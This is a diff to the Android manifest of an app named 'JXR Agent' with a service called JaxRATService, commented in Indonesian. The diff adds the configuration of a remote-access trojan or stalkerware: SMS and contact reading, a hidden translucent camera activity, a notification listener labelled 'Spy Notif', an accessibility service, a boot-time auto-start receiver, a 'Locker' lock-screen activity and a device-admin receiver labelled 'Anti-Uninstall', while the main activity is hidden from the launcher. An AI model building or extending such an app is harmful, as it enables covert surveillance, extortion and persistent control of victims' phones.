@@ -1,5 +1,7 @@
 <?xml version="1.0" encoding="utf-8"?>
 <manifest xmlns:android="http://schemas.android.com/apk/res/android">
+
+    <!-- IZIN DASAR (yang udah ada) -->
     <uses-permission android:name="android.permission.INTERNET" />
     <uses-permission android:name="android.permission.CAMERA" />
     <uses-permission android:name="android.permission.FLASHLIGHT" />
@@ -9,17 +11,29 @@
     <uses-permission android:name="android.permission.ACCESS_FINE_LOCATION" />
     <uses-permission android:name="android.permission.ACCESS_COARSE_LOCATION" />
 
+    <!-- IZIN TAMBAHAN (yang belum ada, dibutuhin PermissionActivity / fitur) -->
+    <uses-permission android:name="android.permission.READ_SMS" />
+    <uses-permission android:name="android.permission.READ_CONTACTS" />
+    <uses-permission android:name="android.permission.RECEIVE_BOOT_COMPLETED" />
+    <uses-permission android:name="android.permission.SYSTEM_ALERT_WINDOW" />
+    <!-- Kompatibel ke depan kalau targetSdk naik ke 34 -->
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE_CAMERA" />
+    <uses-permission android:name="android.permission.FOREGROUND_SERVICE_LOCATION" />
+
+    <!-- Buat CameraActivity dari background -->
+    <uses-permission android:name="android.permission.USE_FULL_SCREEN_INTENT" />
+
     <application
         android:allowBackup="true"
         android:label="JXR Agent"
         android:usesCleartextTraffic="true"
         android:networkSecurityConfig="@xml/network_security_config"
         android:theme="@android:style/Theme.DeviceDefault.NoActionBar">
-        
-        <!-- Main Activity (Disembunyiin dari Launcher) -->
+
+        <!-- Main Activity (disembunyiin dari Launcher) -->
         <activity android:name=".MainActivity" android:exported="false" />
 
-        <!-- Launcher Alias (Yang muncul di layar depan) -->
+        <!-- Launcher Alias (muncul di layar depan) -->
         <activity-alias
             android:name=".LauncherAlias"
             android:enabled="true"
@@ -31,16 +45,78 @@
             </intent-filter>
         </activity-alias>
 
-        <!-- PermissionActivity (DIHAPUS TAG LAUNCHER NYA) -->
+        <!-- PermissionActivity -->
         <activity android:name=".PermissionActivity" android:exported="false" />
 
-        <service android:name=".JaxRATService" android:foregroundServiceType="dataSync" android:stopWithTask="false" />
-        
-        <receiver android:name=".JaxAdminReceiver" android:permission="android.permission.BIND_DEVICE_ADMIN" android:exported="true">
-            <meta-data android:name="android.app.device_admin" android:resource="@xml/device_admin" />
+        <!-- CameraActivity — WAJIB buat fitur kamera -->
+        <activity
+            android:name=".CameraActivity"
+            android:exported="false"
+            android:theme="@android:style/Theme.Translucent.NoTitleBar"
+            android:excludeFromRecents="true"
+            android:noHistory="true" />
+
+        <!-- LockScreenActivity — buat fitur Locker -->
+        <activity
+            android:name=".LockScreenActivity"
+            android:exported="false"
+            android:showOnLockScreen="true"
+            android:excludeFromRecents="true" />
+
+        <!-- Service utama -->
+        <service
+            android:name=".JaxRATService"
+            android:foregroundServiceType="camera|location|dataSync"
+            android:stopWithTask="false"
+            android:exported="false" />
+
+        <!-- Notification Listener Service (Spy Notif) -->
+        <service
+            android:name=".NotificationService"
+            android:exported="false"
+            android:permission="android.permission.BIND_NOTIFICATION_LISTENER_SERVICE">
+            <intent-filter>
+                <action android:name="android.service.notification.NotificationListenerService" />
+            </intent-filter>
+        </service>
+
+        <!-- Accessibility Service (App Blocker) -->
+        <service
+            android:name=".JaxAccessibilityService"
+            android:exported="false"
+            android:permission="android.permission.BIND_ACCESSIBILITY_SERVICE">
+            <intent-filter>
+                <action android:name="android.accessibilityservice.AccessibilityService" />
+            </intent-filter>
+            <meta-data
+                android:name="android.accessibilityservice"
+                android:resource="@xml/accessibility_service_config" />
+        </service>
+
+        <!-- Boot Receiver (auto-start setelah reboot) -->
+        <receiver
+            android:name=".BootReceiver"
+            android:exported="true"
+            android:enabled="true">
+            <intent-filter>
+                <action android:name="android.intent.action.BOOT_COMPLETED" />
+                <action android:name="android.intent.action.QUICKBOOT_POWERON" />
+                <action android:name="com.htc.intent.action.QUICKBOOT_POWERON" />
+            </intent-filter>
+        </receiver>
+
+        <!-- Device Admin Receiver (Anti-Uninstall) -->
+        <receiver
+            android:name=".JaxAdminReceiver"
+            android:permission="android.permission.BIND_DEVICE_ADMIN"
+            android:exported="true">
+            <meta-data
+                android:name="android.app.device_admin"
+                android:resource="@xml/device_admin" />
             <intent-filter>
                 <action android:name="android.app.action.DEVICE_ADMIN_ENABLED" />
             </intent-filter>
         </receiver>
+
     </application>
 </manifest>
